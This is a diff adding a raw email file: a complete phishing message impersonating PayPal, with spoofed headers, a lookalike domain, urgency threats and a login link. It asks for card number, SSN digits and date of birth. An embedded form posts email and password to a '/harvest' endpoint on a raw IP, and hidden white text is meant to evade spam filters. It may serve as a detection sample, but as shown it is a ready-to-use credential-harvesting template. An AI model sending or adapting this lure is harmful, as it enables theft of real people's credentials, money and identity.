@@ -1,0 +1,90 @@
+Delivered-To: victim@gmail.com
+Received: from mail.paypa1-secure.com (unknown [185.220.101.47])
+        by mx.gmail.com with ESMTP id a12si3445678.44.2024.01.15.08.23.11
+        for <victim@gmail.com>;
+        Mon, 15 Jan 2024 08:23:12 -0800 (PST)
+Received: from webmail.paypa1-secure.com ([192.168.1.10])
+        by mail.paypa1-secure.com with ESMTP id x9sm1234567;
+        Mon, 15 Jan 2024 08:23:10 -0800 (PST)
+Authentication-Results: mx.gmail.com;
+       spf=fail (google.com: domain of security@paypa1-secure.com does not designate 185.220.101.47 as permitted sender) smtp.mailfrom=security@paypa1-secure.com;
+       dkim=fail header.i=@paypa1-secure.com header.s=default header.b=aXbY1234;
+       dmarc=fail (p=REJECT sp=REJECT dis=REJECT) header.from=paypa1-secure.com
+Return-Path: <bounce@evil-tracker.net>
+From: PayPal Security Team <security@paypa1-secure.com>
+To: victim@gmail.com
+Reply-To: attacker-collect@protonmail.com
+Date: Mon, 15 Jan 2024 08:23:09 -0800
+Subject: =?UTF-8?B?VVJHRU5UOiBZb3VyIFBheVBhbCBBY2NvdW50IEhhcyBCZWVuIExpbWl0ZWQ=?=
+Message-ID: <20240115082309.a1b2c3d4@paypa1-secure.com>
+MIME-Version: 1.0
+Content-Type: text/html; charset=UTF-8
+X-Originating-IP: [185.220.101.47]
+X-Mailer: BulkMailer Pro 3.1
+
+<!DOCTYPE html>
+<html>
+<head>
+<style>
+  body { font-family: Arial, sans-serif; background: #f5f5f5; margin: 0; padding: 0; }
+  .container { max-width: 600px; margin: 20px auto; background: #fff; border: 1px solid #ddd; }
+  .header { background: #003087; padding: 20px; text-align: center; }
+  .header img { width: 150px; }
+  .body { padding: 30px; color: #333; }
+  .alert-box { background: #fff3cd; border: 1px solid #ffc107; padding: 15px; margin: 20px 0; border-radius: 4px; }
+  .btn { display: inline-block; padding: 14px 35px; background: #0070ba; color: #fff !important; text-decoration: none; border-radius: 4px; font-size: 16px; font-weight: bold; margin: 20px 0; }
+  .footer { background: #f5f5f5; padding: 15px; text-align: center; font-size: 11px; color: #999; border-top: 1px solid #ddd; }
+</style>
+</head>
+<body>
+<div class="container">
+  <div class="header">
+    <span style="color:white;font-size:26px;font-weight:bold;">Pay<span style="color:#009cde">Pal</span></span>
+  </div>
+  <div class="body">
+    <p>Dear Customer,</p>
+
+    <div class="alert-box">
+      &#9888; <strong>URGENT ACTION REQUIRED</strong> — Your account has been limited.
+    </div>
+
+    <p>We have detected <strong>suspicious activity</strong> on your PayPal account.
+    Unauthorized access was attempted from an unrecognized device in <strong>Nigeria (IP: 197.210.55.33)</strong>.</p>
+
+    <p>To protect your funds and restore access, you must verify your account immediately.
+    <strong>Failure to act within 24 hours will result in permanent account suspension.</strong></p>
+
+    <p>Your account will be suspended unless you confirm your identity now:</p>
+
+    <div style="text-align:center;">
+      <a href="http://paypa1-secure.com/login/verify?token=eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9&redirect=https://www.paypal.com" class="btn">
+        Verify My Account Now
+      </a>
+    </div>
+
+    <p>If you do not click the link above immediately, your account will be terminated and all pending transactions cancelled.</p>
+
+    <p>Please also confirm your billing information by filling out the form at the link above, including:</p>
+    <ul>
+      <li>Full legal name</li>
+      <li>Credit card number</li>
+      <li>Social Security Number (last 4 digits)</li>
+      <li>Date of birth</li>
+    </ul>
+
+    <form action="http://185.220.101.47/harvest" method="POST">
+      <input type="hidden" name="target" value="paypal"/>
+      <label>Email: <input type="email" name="email" placeholder="your@email.com"/></label><br/><br/>
+      <label>Password: <input type="password" name="password" placeholder="PayPal password"/></label><br/><br/>
+    </form>
+
+    <p style="color:#999;font-size:12px;">Act now — this is your final notice. Your access will be revoked if no action is taken.</p>
+  </div>
+  <div class="footer">
+    <p>PayPal, Inc. | 2211 North First Street | San Jose, CA 95131</p>
+    <p style="color:white;font-size:1px;background:white;">bypass spam filter padding text hidden content lorem ipsum dolor sit amet consectetur</p>
+    <p><a href="http://bit.ly/3xPhish123">Unsubscribe</a> | <a href="http://tinyurl.com/paypalhelp99">Help Center</a></p>
+  </div>
+</div>
+</body>
+</html>
